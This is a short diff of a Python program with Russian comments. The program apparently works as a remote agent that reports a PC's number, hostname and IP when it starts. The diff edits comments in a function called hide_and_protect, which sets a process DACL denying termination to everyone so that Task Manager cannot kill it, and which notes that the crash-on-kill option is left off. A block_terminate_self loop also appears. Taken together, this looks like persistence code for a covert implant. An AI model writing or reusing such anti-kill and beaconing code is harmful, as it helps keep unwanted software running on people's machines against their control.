@@ -730,13 +730,13 @@ def notify_startup():
         ip = "?"
     send_message(f"✅ ПК #{num} запустился\n🖥 {host}\n🌐 {ip}")
 
-# ================= ЗАЩИТА (БЕЗ BSOD) =================
+# ================= ЗАЩИТА (ТОЛЬКО DACL, БЕЗ BSOD) =================
 
 def hide_and_protect():
     """
-    Устанавливает DACL с запретом PROCESS_TERMINATE —
-    при попытке завершить через Диспетчер задач будет «Отказано в доступе».
-    RtlSetProcessIsCritical НЕ вызывается, BSOD не будет.
+    Только DACL: запрет PROCESS_TERMINATE для всех.
+    При попытке «Снять задачу» в Диспетчере задач — «Отказано в доступе».
+    RtlSetProcessIsCritical не используется — BSOD исключён.
     """
     try:
         kernel32 = ctypes.windll.kernel32
@@ -783,8 +783,7 @@ def hide_and_protect():
             pass
     except Exception:
         pass
-    # критичность НЕ включаем
-    return False
+    return False  # critical всегда False
 
 def block_terminate_self():
     while True:
@@ -918,7 +917,7 @@ def main():
 
     try:
         critical = hide_and_protect()
-        diag(f"critical={critical} (BSOD disabled, DACL active)")
+        diag(f"critical={critical} (DACL active, no BSOD)")
     except Exception:
         pass
 
